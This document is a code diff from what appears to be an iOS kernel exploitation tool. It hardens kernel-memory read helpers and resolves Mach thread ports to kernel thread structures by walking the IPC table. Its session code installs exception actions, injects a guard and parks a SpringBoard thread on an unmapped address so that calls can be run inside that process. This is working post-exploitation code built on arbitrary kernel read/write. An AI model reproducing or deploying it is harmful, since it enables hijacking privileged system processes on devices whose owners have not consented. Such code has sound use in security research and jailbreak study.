@@ -2,7 +2,6 @@
 
 #import <Foundation/Foundation.h>
 #import "krw_private.h"
-#import "rc_compat.h"
 #import "demo_target.h"
 #import <mach/mach.h>
 #import <mach/mach_port.h>
@@ -212,8 +211,11 @@ static BOOL rc_kptr_ok(uint64_t v)
 
 static BOOL rc_read_safe(uint64_t va, void *out, size_t len)
 {
-    if (!rc_kptr_ok(va) || !rc_kptr_ok(va + len - 1)) return NO;
-    return kreadbuf(va, out, len) == 0;
+    if (len == 0) return YES;
+    uint64_t last = 0;
+    if (!out || __builtin_add_overflow(va, len - 1, &last) ||
+        !rc_kptr_ok(va) || !rc_kptr_ok(last)) return NO;
+    return krw_kreadbuf(va, out, len) == KRWStatusOK;
 }
 
 static uint64_t rc64_safe(uint64_t va)
@@ -297,28 +299,50 @@ static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
     return ok;
 }
 
-// Trusted-provenance reads (the pointer comes from a validated kobject or
-// thread struct): plain kread after the canonical range check, no page-table
-// walk.  kvtophys-gated reads are reserved for untrusted pointers.
-static uint64_t rc64_fast(uint64_t va)
-{
-    if (!rc_kptr_ok(va)) return 0;
-    return kread64(va);
-}
-
 static uint64_t rc_tro_of(uint64_t thread)
 {
     if (!rc_kptr_ok(thread)) return 0;
-    uint64_t tro = rc64_fast(thread + RC_THREAD_T_TRO);
+    uint64_t tro = rc64_safe(thread + RC_THREAD_T_TRO);
     if (!rc_kptr_ok(tro)) return 0;
-    if (rc64_fast(tro) != thread) return 0;
+    if (rc64_safe(tro) != thread) return 0;
     return tro;
 }
 
 // Resolve a thread port name in our own task to its kernel thread struct.
 static uint64_t rc_thread_by_port(mach_port_t port)
 {
-    uint64_t thr = task_get_ipc_port_kobject(task_self(), port);
+    const RCDemoLayout *layout = RC_LAYOUT;
+    if (!layout || port == MACH_PORT_NULL) return 0;
+
+    uint64_t mask = (UINT64_C(1) << 39) - 1;
+    uint64_t sign = UINT64_C(1) << 38;
+    uint64_t space = rc64_safe(
+        layout->self_task + layout->task_itk_space) & mask;
+    if (space & sign) space |= ~mask;
+
+    uint64_t table = rc64_safe(space + layout->ipc_space_table) & mask;
+    const uint64_t smr = UINT64_C(2) << 37;
+    if ((table & smr) == 0) {
+        if (table) table = (table & (UINT64_C(0xffffffffffffc000) & ~smr)) |
+            smr;
+    } else {
+        table = (table & (UINT64_C(0xffffffffffffffe0) & ~smr)) | smr;
+    }
+    table &= mask;
+    if (table & sign) table |= ~mask;
+
+    // A Mach port name supplies an entry index in the task-owned IPC table.
+    // Each entry spans ipc_entry_size bytes and owns an object pointer. That
+    // object owns a kobject pointer at ipc_port_kobject for the port lifetime.
+    uint64_t index = (uint64_t)(uint32_t)port >> 8;
+    uint64_t entry = 0;
+    if (!rc_kptr_ok(space) || !rc_kptr_ok(table) ||
+        __builtin_mul_overflow(index, layout->ipc_entry_size, &entry) ||
+        __builtin_add_overflow(table, entry, &entry)) return 0;
+    uint64_t object = rc64_safe(entry + layout->ipc_entry_object) & mask;
+    if (object & sign) object |= ~mask;
+    uint64_t thr = rc64_safe(object + layout->ipc_port_kobject) & mask;
+    if (thr & sign) thr |= ~mask;
     return rc_tro_of(thr) ? thr : 0;
 }
 
@@ -450,15 +474,15 @@ static uint64_t rc_proc_by_name(const char *name)
 static int rc_task_threads2(uint64_t task, uint64_t *out, int max)
 {
     uint64_t head = task + RC_TASK_THREADS;
-    uint64_t cur = rc64_fast(head);
+    uint64_t cur = rc64_safe(head);
     int count = 0;
     for (int i = 0; i < max + 16 && cur && cur != head; i++) {
         if (!rc_kptr_ok(cur)) break;
         uint64_t tro = rc_tro_of(cur);
-        if (tro && rc64_fast(tro + RC_TRO_TASK) == task) {
+        if (tro && rc64_safe(tro + RC_TRO_TASK) == task) {
             if (count < max) out[count++] = cur;
         }
-        uint64_t next = rc64_fast(cur + RC_THREAD_CHAIN);
+        uint64_t next = rc64_safe(cur + RC_THREAD_CHAIN);
         if (next == cur) break;
         cur = next;
     }
@@ -473,7 +497,7 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
     if (!rc_kptr_ok(thread)) return 0;
     uint64_t rawv = 0;
     for (int attempt = 0; attempt < 80; attempt++) {
-        rawv = rc64_fast(thread + RC_LAYOUT->thread_machine_kstackptr);
+        rawv = rc64_safe(thread + RC_LAYOUT->thread_machine_kstackptr);
         if (rawv) break;
         usleep(25000);
     }
@@ -528,7 +552,7 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack, uint64_t initialTro,
     // bytes. The return word is at FP+8, and the decoded signed byte offset
     // selects X27's spill within the same mapped range.
     uint8_t *bytes = malloc(size);
-    if (!bytes || kreadbuf(sp, bytes, size) != 0) {
+    if (!bytes || krw_kreadbuf(sp, bytes, size) != KRWStatusOK) {
         free(bytes);
         return 0;
     }
@@ -646,7 +670,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         NSLog(@"[rc] install: cannot resolve dummy thread");
         return NO;
     }
-    uint64_t dummyTro = rc64_fast(dummyThread + RC_THREAD_T_TRO);
+    uint64_t dummyTro = rc64_safe(dummyThread + RC_THREAD_T_TRO);
     uint64_t mutexQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     uint32_t mutexData = (uint32_t)mutexQword;
     uint32_t mutexTail = (uint32_t)(mutexQword >> 32);
@@ -982,7 +1006,7 @@ static void rc_reply(rc_exception_message *exc, rc_thread_state64 *state)
 
 // Start a session: install actions, inject the guard, and park the target on
 // an unmapped PC so every call begins with a pending BAD_ACCESS.  The task is
-// passed in explicitly (proc_task of the owning process) so the guard write
+// passed in explicitly from the validated owning proc so the guard write
 // never depends on the thread_ro layout.
 static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
                              uint64_t task)
@@ -1135,11 +1159,11 @@ static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
 int rc_run(void)
 {
     int ok = 0;
-    jbinfo_initialize_boot_constants();
 
     pid_t livePID = RCDemoPIDForName("SpringBoard");
     uint64_t proc = rc_proc_by_name("SpringBoard");
-    uint64_t task = proc ? proc_task(proc) : 0;
+    uint64_t task = 0;
+    if (proc) RCDemoResolveTaskForProc(proc, &task, NULL);
     uint32_t pid = proc ? rc32_safe(proc + RC_LAYOUT->proc_pid) : 0;
     uint64_t threads[16] = {0};
     int threadCount = task ? rc_task_threads2(task, threads, 16) : 0;
